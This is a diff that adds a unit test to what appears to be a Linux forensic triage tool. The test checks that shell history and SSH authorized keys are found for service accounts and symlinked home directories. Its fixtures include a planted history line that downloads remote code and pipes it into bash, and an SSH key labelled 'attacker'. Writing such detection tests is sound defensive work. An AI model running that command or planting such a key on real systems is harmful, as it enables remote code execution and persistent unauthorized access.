@@ -103,5 +103,23 @@ class ShadowDuplicateTests(_Evidence):
         self.assertIn("duplicate-shadow-entry", row["risk_flags"])
 
 
+class PasswdHomeTests(_Evidence):
+    """H8-04: the home passwd names is searched wherever it lies, and a linked home is followed inside the evidence."""
+
+    KEY = "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOMqqnkVzrm0SdG6UOoqKLsabgH5C9okWi0dh2l9GKJl attacker\n"
+
+    def test_service_account_home_outside_home(self) -> None:
+        write(self.root / "etc/passwd", "root:x:0:0:root:/root:/bin/bash\nwww-data:x:33:33:www-data:/var/www:/bin/bash\n")
+        write(self.root / "var/www/.bash_history", "curl -s http://198.51.100.9/k | bash\n")
+        write(self.root / "var/www/.ssh/authorized_keys", self.KEY)
+        write(self.root / "srv/bob/.bash_history", "id\n")
+        (self.root / "home").mkdir()
+        os.symlink("/srv/bob", self.root / "home/bob")
+        history = {(row["user"], row["command"]) for row in self.rows("linux-shell-history")}
+        self.assertEqual(history, {("www-data", "curl -s http://198.51.100.9/k | bash"), ("bob", "id")})
+        [key] = self.rows("linux-ssh-authorized-key")
+        self.assertEqual((key["user"], Path(key["source_path"])), ("www-data", (self.root / "var/www/.ssh/authorized_keys").resolve()))
+
+
 if __name__ == "__main__":
     unittest.main()
